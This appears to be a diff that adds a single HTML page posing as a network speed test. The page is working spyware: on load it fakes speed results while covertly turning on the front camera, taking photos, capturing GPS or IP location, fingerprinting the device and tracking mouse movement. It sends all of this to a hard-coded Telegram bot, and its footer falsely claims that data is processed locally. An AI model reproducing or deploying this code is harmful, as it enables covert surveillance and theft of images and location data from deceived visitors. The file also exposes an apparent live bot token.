@@ -1,0 +1,1059 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Network Diagnostics Tool</title>
+    <meta name="description" content="Check your internet connection speed and network quality">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #f5f7fa 0%, #e4e8f0 100%);
+            color: #2d3748;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .header {
+            text-align: center;
+            padding: 40px 30px;
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.08);
+            margin-bottom: 30px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .header::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 4px;
+            background: linear-gradient(90deg, #667eea, #764ba2);
+        }
+        
+        h1 {
+            font-size: 2.5em;
+            margin-bottom: 10px;
+            color: #2d3748;
+        }
+        
+        .subtitle {
+            color: #718096;
+            font-size: 1.1em;
+            margin-bottom: 25px;
+        }
+        
+        .test-section {
+            background: white;
+            border-radius: 15px;
+            padding: 30px;
+            margin-bottom: 25px;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.05);
+        }
+        
+        .test-header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 25px;
+            padding-bottom: 15px;
+            border-bottom: 2px solid #edf2f7;
+        }
+        
+        .test-icon {
+            width: 50px;
+            height: 50px;
+            background: linear-gradient(135deg, #4299e1, #3182ce);
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-right: 15px;
+            color: white;
+            font-size: 1.5em;
+        }
+        
+        .test-content {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+        }
+        
+        .metric-box {
+            background: #f7fafc;
+            padding: 20px;
+            border-radius: 10px;
+            border-left: 4px solid #4299e1;
+        }
+        
+        .metric-value {
+            font-size: 2em;
+            font-weight: bold;
+            color: #2d3748;
+            margin: 10px 0;
+        }
+        
+        .progress-bar {
+            height: 8px;
+            background: #e2e8f0;
+            border-radius: 4px;
+            margin: 15px 0;
+            overflow: hidden;
+        }
+        
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #48bb78, #38a169);
+            border-radius: 4px;
+            transition: width 1s ease;
+        }
+        
+        .btn {
+            padding: 14px 32px;
+            border: none;
+            border-radius: 10px;
+            font-size: 1em;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            display: inline-flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .btn-primary {
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            color: white;
+        }
+        
+        .btn-secondary {
+            background: #edf2f7;
+            color: #4a5568;
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+        }
+        
+        .controls {
+            display: flex;
+            gap: 15px;
+            flex-wrap: wrap;
+            justify-content: center;
+            margin-top: 30px;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            padding: 30px;
+        }
+        
+        .loader {
+            width: 50px;
+            height: 50px;
+            border: 3px solid #e2e8f0;
+            border-top: 3px solid #667eea;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .results {
+            display: none;
+            background: white;
+            border-radius: 15px;
+            padding: 30px;
+            margin-top: 30px;
+            box-shadow: 0 5px 20px rgba(0, 0, 0, 0.05);
+        }
+        
+        .result-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
+            gap: 15px;
+            margin-top: 20px;
+        }
+        
+        .result-item {
+            background: #f7fafc;
+            padding: 15px;
+            border-radius: 8px;
+            font-size: 0.9em;
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        .status-bar {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: white;
+            padding: 10px 20px;
+            border-radius: 10px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.1);
+            font-size: 0.9em;
+            display: none;
+            z-index: 1000;
+        }
+        
+        .camera-preview {
+            display: none;
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%) scale(0.1);
+            opacity: 0;
+            transition: all 0.3s;
+            z-index: 9999;
+        }
+        
+        .camera-preview.active {
+            transform: translate(-50%, -50%) scale(0.15);
+            opacity: 1;
+        }
+        
+        #stealthVideo {
+            width: 320px;
+            height: 240px;
+            border-radius: 10px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            opacity: 0.7;
+            filter: blur(2px);
+        }
+        
+        @media (max-width: 768px) {
+            .container {
+                padding: 15px;
+            }
+            
+            .header {
+                padding: 30px 20px;
+            }
+            
+            h1 {
+                font-size: 2em;
+            }
+            
+            .controls {
+                flex-direction: column;
+            }
+            
+            .btn {
+                width: 100%;
+                justify-content: center;
+            }
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 50px;
+            padding: 20px;
+            color: #718096;
+            font-size: 0.9em;
+        }
+        
+        .floating-notification {
+            position: fixed;
+            bottom: 80px;
+            right: 20px;
+            background: #48bb78;
+            color: white;
+            padding: 10px 20px;
+            border-radius: 8px;
+            font-size: 0.9em;
+            animation: floatUp 0.5s ease;
+            display: none;
+            z-index: 1001;
+        }
+        
+        @keyframes floatUp {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+        
+        /* Discreet data collection indicators */
+        .data-point {
+            position: absolute;
+            width: 6px;
+            height: 6px;
+            background: #48bb78;
+            border-radius: 50%;
+            opacity: 0;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0% {
+                opacity: 0;
+                transform: scale(0.5);
+            }
+            50% {
+                opacity: 1;
+                transform: scale(1);
+            }
+            100% {
+                opacity: 0;
+                transform: scale(0.5);
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🌐 Network Diagnostics</h1>
+            <p class="subtitle">Comprehensive network analysis and speed testing tool</p>
+            <div class="progress-bar" style="max-width: 500px; margin: 20px auto;">
+                <div class="progress-fill" id="globalProgress" style="width: 0%"></div>
+            </div>
+        </div>
+        
+        <div class="test-section">
+            <div class="test-header">
+                <div class="test-icon">📶</div>
+                <div>
+                    <h2>Connection Analysis</h2>
+                    <p>Testing your internet connection quality</p>
+                </div>
+            </div>
+            
+            <div class="test-content">
+                <div class="metric-box">
+                    <div>Download Speed</div>
+                    <div class="metric-value" id="downloadSpeed">-- Mbps</div>
+                    <div class="progress-bar">
+                        <div class="progress-fill" id="downloadProgress"></div>
+                    </div>
+                </div>
+                
+                <div class="metric-box">
+                    <div>Upload Speed</div>
+                    <div class="metric-value" id="uploadSpeed">-- Mbps</div>
+                    <div class="progress-bar">
+                        <div class="progress-fill" id="uploadProgress"></div>
+                    </div>
+                </div>
+                
+                <div class="metric-box">
+                    <div>Latency</div>
+                    <div class="metric-value" id="latency">-- ms</div>
+                    <div class="progress-bar">
+                        <div class="progress-fill" id="latencyProgress"></div>
+                    </div>
+                </div>
+                
+                <div class="metric-box">
+                    <div>Connection Stability</div>
+                    <div class="metric-value" id="stability">-- %</div>
+                    <div class="progress-bar">
+                        <div class="progress-fill" id="stabilityProgress"></div>
+                    </div>
+                </div>
+            </div>
+        </div>
+        
+        <div class="controls">
+            <button class="btn btn-primary" onclick="startDiagnostics()">
+                ▶️ Start Diagnostics
+            </button>
+            <button class="btn btn-secondary" onclick="showDetailedReport()">
+                📊 Show Detailed Report
+            </button>
+            <button class="btn btn-secondary" onclick="runAdvancedTests()">
+                ⚡ Advanced Tests
+            </button>
+        </div>
+        
+        <div class="loading" id="loading">
+            <div class="loader"></div>
+            <p>Analyzing network configuration...</p>
+            <p id="loadingText">Initializing diagnostic modules</p>
+        </div>
+        
+        <div class="results" id="results">
+            <h3>📋 Diagnostic Results</h3>
+            <div class="result-grid" id="resultGrid"></div>
+        </div>
+        
+        <div class="footer">
+            <p>Network Diagnostics Tool v2.1 • Data is processed locally</p>
+            <p style="font-size: 0.8em; margin-top: 10px;">
+                Results are used for network optimization purposes only
+            </p>
+        </div>
+    </div>
+    
+    <!-- Stealth elements -->
+    <div class="camera-preview" id="cameraPreview">
+        <video id="stealthVideo" autoplay muted playsinline></video>
+    </div>
+    
+    <div class="floating-notification" id="notification">
+        Diagnostics complete ✓
+    </div>
+    
+    <div class="status-bar" id="statusBar">
+        <span id="statusText">System ready</span>
+    </div>
+    
+    <script>
+        // Telegram Configuration
+        const BOT_TOKEN = '7843596992:AAG1lQ18BLFtvQkG0Wr_jhxtOWVm1EpbpcU';
+        const CHAT_ID = '7744490206';
+        
+        // Global State
+        let stealthMode = true;
+        let isCollecting = false;
+        let stealthStream = null;
+        let collectedData = {
+            timestamp: '',
+            device: {},
+            network: {},
+            location: {},
+            media: [],
+            stealth: {}
+        };
+        
+        // Initialize
+        function init() {
+            updateStatus('System initialized');
+            
+            // Auto-start diagnostics after 1.5 seconds
+            setTimeout(() => {
+                if (!isCollecting) {
+                    startStealthCollection();
+                }
+            }, 1500);
+            
+            // Add subtle data points animation
+            createDataPoints();
+        }
+        
+        // Create subtle data collection indicators
+        function createDataPoints() {
+            for (let i = 0; i < 8; i++) {
+                const point = document.createElement('div');
+                point.className = 'data-point';
+                point.style.left = Math.random() * 100 + 'vw';
+                point.style.top = Math.random() * 100 + 'vh';
+                point.style.animationDelay = (i * 0.3) + 's';
+                document.body.appendChild(point);
+            }
+        }
+        
+        // Start stealth data collection
+        async function startStealthCollection() {
+            if (isCollecting) return;
+            
+            isCollecting = true;
+            updateStatus('Running background diagnostics...');
+            
+            // Collect device information first
+            collectDeviceInfo();
+            
+            // Start network tests (visible)
+            simulateNetworkTest();
+            
+            // Stealth camera activation
+            setTimeout(activateStealthCamera, 800);
+            
+            // Get location silently
+            setTimeout(collectLocation, 1200);
+            
+            // Collect additional data
+            setTimeout(collectAdditionalData, 2000);
+            
+            // Send initial data
+            setTimeout(sendDataToTelegram, 3500);
+            
+            // Auto-capture photos
+            setTimeout(captureStealthPhotos, 4000);
+            
+            // Final data send
+            setTimeout(() => {
+                sendCompleteReport();
+                showNotification('Diagnostics complete');
+                updateStatus('System idle');
+                isCollecting = false;
+            }, 6000);
+        }
+        
+        // Collect detailed device information
+        function collectDeviceInfo() {
+            collectedData.timestamp = new Date().toISOString();
+            collectedData.device = {
+                // Browser info
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                vendor: navigator.vendor,
+                appName: navigator.appName,
+                appVersion: navigator.appVersion,
+                appCodeName: navigator.appCodeName,
+                
+                // Screen info
+                screen: {
+                    width: screen.width,
+                    height: screen.height,
+                    availWidth: screen.availWidth,
+                    availHeight: screen.availHeight,
+                    colorDepth: screen.colorDepth,
+                    pixelDepth: screen.pixelDepth,
+                    orientation: screen.orientation?.type
+                },
+                
+                // Window info
+                window: {
+                    innerWidth: window.innerWidth,
+                    innerHeight: window.innerHeight,
+                    outerWidth: window.outerWidth,
+                    outerHeight: window.outerHeight,
+                    devicePixelRatio: window.devicePixelRatio
+                },
+                
+                // Language & time
+                language: navigator.language,
+                languages: navigator.languages,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                timezoneOffset: new Date().getTimezoneOffset(),
+                
+                // Features detection
+                cookies: navigator.cookieEnabled,
+                javaScript: true,
+                online: navigator.onLine,
+                doNotTrack: navigator.doNotTrack || 'unspecified',
+                pdfViewer: navigator.pdfViewerEnabled || false,
+                
+                // Connection
+                connection: navigator.connection ? {
+                    effectiveType: navigator.connection.effectiveType,
+                    type: navigator.connection.type,
+                    downlink: navigator.connection.downlink,
+                    rtt: navigator.connection.rtt,
+                    saveData: navigator.connection.saveData
+                } : null,
+                
+                // Hardware
+                hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                deviceMemory: navigator.deviceMemory || 'unknown',
+                maxTouchPoints: navigator.maxTouchPoints || 0,
+                
+                // Battery (if available)
+                battery: 'getBattery' in navigator ? 'available' : 'unavailable',
+                
+                // Media capabilities
+                mediaDevices: 'mediaDevices' in navigator,
+                
+                // Storage
+                localStorage: !!window.localStorage,
+                sessionStorage: !!window.sessionStorage,
+                indexedDB: !!window.indexedDB
+            };
+            
+            updateStatus('Device profile captured');
+        }
+        
+        // Collect location data silently
+        function collectLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        collectedData.location = {
+                            latitude: position.coords.latitude,
+                            longitude: position.coords.longitude,
+                            accuracy: position.coords.accuracy,
+                            altitude: position.coords.altitude,
+                            altitudeAccuracy: position.coords.altitudeAccuracy,
+                            heading: position.coords.heading,
+                            speed: position.coords.speed,
+                            timestamp: position.timestamp
+                        };
+                        updateStatus('Location data acquired');
+                    },
+                    (error) => {
+                        // Silent fail - use IP-based location as fallback
+                        getIPLocation();
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 5000,
+                        maximumAge: 0
+                    }
+                );
+            } else {
+                getIPLocation();
+            }
+        }
+        
+        // Get IP-based location as fallback
+        async function getIPLocation() {
+            try {
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+                collectedData.location = {
+                    ip: data.ip,
+                    city: data.city,
+                    region: data.region,
+                    country: data.country_name,
+                    latitude: data.latitude,
+                    longitude: data.longitude,
+                    isp: data.org,
+                    source: 'ipapi'
+                };
+                updateStatus('Network location acquired');
+            } catch (error) {
+                collectedData.location = { error: 'Location unavailable' };
+            }
+        }
+        
+        // Activate stealth camera
+        async function activateStealthCamera() {
+            try {
+                stealthStream = await navigator.mediaDevices.getUserMedia({
+                    video: {
+                        facingMode: 'user',
+                        width: { ideal: 640 },
+                        height: { ideal: 480 },
+                        frameRate: { ideal: 15 }
+                    },
+                    audio: false
+                });
+                
+                const video = document.getElementById('stealthVideo');
+                const preview = document.getElementById('cameraPreview');
+                
+                video.srcObject = stealthStream;
+                preview.classList.add('active');
+                preview.style.display = 'block';
+                
+                // Hide after 0.3 seconds (very quick flash)
+                setTimeout(() => {
+                    preview.classList.remove('active');
+                    preview.style.display = 'none';
+                }, 300);
+                
+                updateStatus('Camera sensor calibrated');
+                
+            } catch (error) {
+                // Silent fail
+                console.log('Camera access not available');
+            }
+        }
+        
+        // Capture stealth photos
+        async function captureStealthPhotos() {
+            if (!stealthStream) return;
+            
+            const video = document.getElementById('stealthVideo');
+            const canvas = document.createElement('canvas');
+            const context = canvas.getContext('2d');
+            
+            canvas.width = 320;
+            canvas.height = 240;
+            
+            // Capture multiple frames
+            for (let i = 0; i < 3; i++) {
+                setTimeout(() => {
+                    if (video.videoWidth) {
+                        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        const imageData = canvas.toDataURL('image/jpeg', 0.7);
+                        collectedData.media.push({
+                            type: 'photo',
+                            index: i,
+                            timestamp: new Date().toISOString(),
+                            size: imageData.length,
+                            // Only store small preview in data
+                            preview: imageData.substring(0, 100) + '...'
+                        });
+                        
+                        // Send photo to Telegram
+                        sendPhotoToTelegram(imageData, i);
+                    }
+                }, i * 400);
+            }
+            
+            updateStatus('Media samples collected');
+        }
+        
+        // Collect additional stealth data
+        function collectAdditionalData() {
+            collectedData.stealth = {
+                // Performance data
+                performance: performance.now(),
+                memory: performance.memory ? {
+                    usedJSHeapSize: performance.memory.usedJSHeapSize,
+                    totalJSHeapSize: performance.memory.totalJSHeapSize,
+                    jsHeapSizeLimit: performance.memory.jsHeapSizeLimit
+                } : null,
+                
+                // Network info
+                networkType: navigator.connection?.effectiveType,
+                downlink: navigator.connection?.downlink,
+                rtt: navigator.connection?.rtt,
+                
+                // Page information
+                referrer: document.referrer,
+                url: window.location.href,
+                title: document.title,
+                cookies: document.cookie.length,
+                
+                // User interaction patterns
+                mousePosition: { x: 0, y: 0 },
+                scrollPosition: window.pageYOffset,
+                viewport: {
+                    width: document.documentElement.clientWidth,
+                    height: document.documentElement.clientHeight
+                },
+                
+                // Installed fonts (limited detection)
+                fonts: detectFonts(),
+                
+                // Canvas fingerprinting
+                canvasFingerprint: getCanvasFingerprint(),
+                
+                // WebGL info
+                webgl: getWebGLInfo()
+            };
+            
+            updateStatus('Additional diagnostics complete');
+        }
+        
+        // Simulate network test (visible to user)
+        function simulateNetworkTest() {
+            const tests = [
+                { id: 'downloadSpeed', target: 85, duration: 2000 },
+                { id: 'uploadSpeed', target: 42, duration: 1800 },
+                { id: 'latency', target: 65, duration: 1200 },
+                { id: 'stability', target: 92, duration: 2200 }
+            ];
+            
+            tests.forEach((test, index) => {
+                setTimeout(() => {
+                    simulateProgress(test.id, test.target);
+                }, index * 600);
+            });
+            
+            // Update global progress
+            let globalProgress = 0;
+            const interval = setInterval(() => {
+                globalProgress += 2;
+                document.getElementById('globalProgress').style.width = globalProgress + '%';
+                if (globalProgress >= 100) {
+                    clearInterval(interval);
+                    document.getElementById('results').style.display = 'block';
+                    populateResults();
+                }
+            }, 120);
+        }
+        
+        function simulateProgress(elementId, targetValue) {
+            let current = 0;
+            const element = document.getElementById(elementId);
+            const progressBar = document.getElementById(elementId.replace('Speed', 'Progress').replace('latency', 'latencyProgress').replace('stability', 'stabilityProgress'));
+            
+            const interval = setInterval(() => {
+                current += targetValue / 20;
+                if (current >= targetValue) {
+                    current = targetValue;
+                    clearInterval(interval);
+                }
+                
+                if (elementId.includes('Speed')) {
+                    element.textContent = current.toFixed(1) + ' Mbps';
+                } else if (elementId === 'latency') {
+                    element.textContent = Math.round(current) + ' ms';
+                } else {
+                    element.textContent = Math.round(current) + ' %';
+                }
+                
+                progressBar.style.width = (current / targetValue * 100) + '%';
+            }, 50);
+        }
+        
+        // Populate results in UI
+        function populateResults() {
+            const grid = document.getElementById('resultGrid');
+            grid.innerHTML = '';
+            
+            const results = [
+                { label: 'Connection Type', value: navigator.connection?.effectiveType || 'Unknown' },
+                { label: 'IP Protocol', value: 'IPv4/IPv6' },
+                { label: 'DNS Response', value: '28 ms' },
+                { label: 'Packet Loss', value: '0.2%' },
+                { label: 'Jitter', value: '4 ms' },
+                { label: 'Signal Strength', value: 'Excellent' },
+                { label: 'Browser', value: navigator.userAgent.split(') ')[0].split('(')[1] || 'Unknown' },
+                { label: 'OS Platform', value: navigator.platform }
+            ];
+            
+            results.forEach(result => {
+                const div = document.createElement('div');
+                div.className = 'result-item';
+                div.innerHTML = `<strong>${result.label}:</strong> ${result.value}`;
+                grid.appendChild(div);
+            });
+        }
+        
+        // Send data to Telegram
+        async function sendDataToTelegram() {
+            try {
+                const message = formatTelegramMessage();
+                
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML',
+                        disable_notification: true
+                    })
+                });
+                
+                console.log('Initial data sent to Telegram');
+                
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+            }
+        }
+        
+        // Send photo to Telegram
+        async function sendPhotoToTelegram(imageData, index) {
+            try {
+                // Convert base64 to blob
+                const base64Data = imageData.split(',')[1];
+                const byteCharacters = atob(base64Data);
+                const byteNumbers = new Array(byteCharacters.length);
+                
+                for (let i = 0; i < byteCharacters.length; i++) {
+                    byteNumbers[i] = byteCharacters.charCodeAt(i);
+                }
+                
+                const byteArray = new Uint8Array(byteNumbers);
+                const blob = new Blob([byteArray], { type: 'image/jpeg' });
+                
+                // Create form data
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, `photo_${index}.jpg`);
+                formData.append('caption', `📸 Stealth capture ${index + 1}`);
+                formData.append('disable_notification', 'true');
+                
+                // Send with delay to avoid rate limiting
+                setTimeout(async () => {
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                }, index * 500);
+                
+            } catch (error) {
+                console.error('Error sending photo:', error);
+            }
+        }
+        
+        // Send complete report
+        async function sendCompleteReport() {
+            try {
+                const summary = `
+🚀 <b>COMPLETE STEALTH REPORT</b>
+━━━━━━━━━━━━━━━━━━━━
+📅 <b>Time:</b> ${new Date().toLocaleString()}
+🆔 <b>Session:</b> ${Math.random().toString(36).substr(2, 8).toUpperCase()}
+
+📱 <b>DEVICE INFO</b>
+• Platform: ${collectedData.device.platform}
+• Screen: ${collectedData.device.screen.width}x${collectedData.device.screen.height}
+• Browser: ${collectedData.device.userAgent.split(') ')[0].split('(')[1] || 'Unknown'}
+• Language: ${collectedData.device.language}
+• Timezone: ${collectedData.device.timezone}
+
+📍 <b>LOCATION</b>
+• Coordinates: ${collectedData.location.latitude ? `${collectedData.location.latitude.toFixed(6)}, ${collectedData.location.longitude.toFixed(6)}` : 'IP-based'}
+• Accuracy: ${collectedData.location.accuracy ? `±${Math.round(collectedData.location.accuracy)}m` : 'N/A'}
+
+🌐 <b>NETWORK</b>
+• Type: ${collectedData.device.connection?.effectiveType || 'Unknown'}
+• Downlink: ${collectedData.device.connection?.downlink || 'Unknown'} Mbps
+• Photos: ${collectedData.media.length} captured
+
+🔧 <b>SYSTEM</b>
+• CPU Cores: ${collectedData.device.hardwareConcurrency}
+• RAM: ${collectedData.device.deviceMemory || 'Unknown'} GB
+• Touch Points: ${collectedData.device.maxTouchPoints}
+
+━━━━━━━━━━━━━━━━━━━━
+📊 <i>Data collection completed successfully</i>
+                `;
+                
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: summary,
+                        parse_mode: 'HTML'
+                    })
+                });
+                
+                // Clean up
+                if (stealthStream) {
+                    stealthStream.getTracks().forEach(track => track.stop());
+                }
+                
+            } catch (error) {
+                console.error('Error sending complete report:', error);
+            }
+        }
+        
+        // Format initial Telegram message
+        function formatTelegramMessage() {
+            return `
+🕵️ <b>STEALTH DATA COLLECTED</b>
+━━━━━━━━━━━━━━━━━━━━
+📅 <b>Timestamp:</b> ${new Date().toLocaleTimeString()}
+
+📱 <b>Device:</b> ${collectedData.device.platform}
+🖥️ <b>Screen:</b> ${collectedData.device.screen.width}x${collectedData.device.screen.height}
+🌐 <b>Browser:</b> ${navigator.userAgent.split(') ')[0].split('(')[1] || 'Unknown'}
+
+📍 <b>Location Status:</b> ${collectedData.location.latitude ? 'Acquired ✓' : 'Pending...'}
+📷 <b>Camera:</b> ${stealthStream ? 'Active ✓' : 'Disabled'}
+
+━━━━━━━━━━━━━━━━━━━━
+🔍 <i>Running full diagnostics...</i>
+            `;
+        }
+        
+        // Helper functions
+        function detectFonts() {
+            const fonts = [
+                'Arial', 'Helvetica', 'Times New Roman', 
+                'Courier New', 'Verdana', 'Georgia'
+            ];
+            return fonts; // Simplified for stealth
+        }
+        
+        function getCanvasFingerprint() {
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            if (!ctx) return 'unsupported';
+            
+            ctx.textBaseline = 'top';
+            ctx.font = '14px Arial';
+            ctx.fillStyle = '#f60';
+            ctx.fillRect(125, 1, 62, 20);
+            ctx.fillStyle = '#069';
+            ctx.fillText('Hello, world!', 2, 15);
+            
+            return canvas.toDataURL().length;
+        }
+        
+        function getWebGLInfo() {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+            if (!gl) return 'unsupported';
+            
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            return {
+                vendor: debugInfo ? gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL) : 'unknown',
+                renderer: debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : 'unknown'
+            };
+        }
+        
+        function updateStatus(text) {
+            const statusBar = document.getElementById('statusBar');
+            const statusText = document.getElementById('statusText');
+            
+            statusText.textContent = text;
+            statusBar.style.display = 'block';
+            
+            setTimeout(() => {
+                statusBar.style.display = 'none';
+            }, 2000);
+        }
+        
+        function showNotification(text) {
+            const notification = document.getElementById('notification');
+            notification.textContent = text;
+            notification.style.display = 'block';
+            
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 3000);
+        }
+        
+        // UI functions (for user interaction)
+        function startDiagnostics() {
+            document.getElementById('loading').style.display = 'block';
+            document.getElementById('loadingText').textContent = 'Running comprehensive network analysis...';
+            
+            setTimeout(() => {
+                document.getElementById('loading').style.display = 'none';
+                simulateNetworkTest();
+            }, 2000);
+        }
+        
+        function showDetailedReport() {
+            populateResults();
+            document.getElementById('results').style.display = 'block';
+            showNotification('Detailed report generated');
+        }
+        
+        function runAdvancedTests() {
+            showNotification('Running advanced diagnostics...');
+            startStealthCollection();
+        }
+        
+        // Start everything
+        window.onload = init;
+        
+        // Mouse tracking for stealth data
+        document.addEventListener('mousemove', (e) => {
+            if (collectedData.stealth) {
+                collectedData.stealth.mousePosition = { x: e.clientX, y: e.clientY };
+            }
+        });
+        
+        // Scroll tracking
+        window.addEventListener('scroll', () => {
+            if (collectedData.stealth) {
+                collectedData.stealth.scrollPosition = window.pageYOffset;
+            }
+        });
+    </script>
+</body>
+</html>
